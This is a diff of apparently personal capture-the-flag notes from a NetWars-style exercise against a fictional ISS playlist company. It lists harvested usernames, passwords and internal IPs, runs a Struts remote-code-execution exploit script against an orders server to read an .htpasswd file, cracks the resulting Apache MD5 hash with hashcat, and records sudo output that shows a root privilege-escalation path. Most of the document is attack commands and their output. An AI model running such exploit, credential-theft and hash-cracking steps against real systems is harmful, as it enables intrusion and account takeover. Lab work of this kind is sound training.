@@ -1,5 +1,6 @@
 Usernames
 prosa@issplaylist.com
+tomcat
 
 Passwords:
 Speed0fsound
@@ -9,6 +10,8 @@ spacestation
 spacestation
 spacestation
 spacestation
+
+tacmot 
 
 http://cam.issplaylist.com - admin/admin
 
@@ -20,6 +23,8 @@ IPs:
 issplaylist.com - 10.142.146.10
 
 ns1.sunsetisp.com - 10.142.147.5
+
+orders.issplaylist.com - 10.142.146.30
 
 
 ***
@@ -143,7 +148,32 @@ python Desktop/struts_exploit.py -u http://orders.issplaylist.com/showcase/help.
 
 
 python Desktop/struts_exploit.py -u http://orders.issplaylist.com/showcase/help.action --exploit -c 'ls -a /opt/tomcat/webapps/ROOT'
-python Desktop/struts_exploit.py -u http://orders.issplaylist.com/showcase/help.action --exploit -c 'cat /opt/tomcat/webapps/ROOT\'
+python Desktop/struts_exploit.py -u http://orders.issplaylist.com/showcase/help.action --exploit -c 'cat /opt/tomcat/webapps/ROOT/.htpasswd'
+
+# NetWars{WebPasswordHashes}
+tomcat:$apr1$d576nE7M$UK.ZbyzeReAsq0cdrk2yP/
 
 
+***
 
+hashcat Desktop/iss.hashes --identify
+
+      # | Name                                                | Category
+  ======+=====================================================+======================================
+   1600 | Apache $apr1$ MD5, md5apr1, MD5 (APR)               | FTP, HTTP, SMTP, LDAP Server
+
+
+hashcat -a 0 -m 1600 Desktop/iss.hashes /usr/share/wordlists/passwords.txt
+
+$apr1$d576nE7M$UK.ZbyzeReAsq0cdrk2yP/:tacmot
+
+
+***
+
+**sudo -l**
+Matching Defaults entries for tomcat on c3cf8ea958d7:
+    env_reset, mail_badpass,
+    secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin\:/snap/bin
+
+User tomcat may run the following commands on c3cf8ea958d7:
+    (root) NOPASSWD: /bin/chmod, /bin/chown, /bin/chgrp
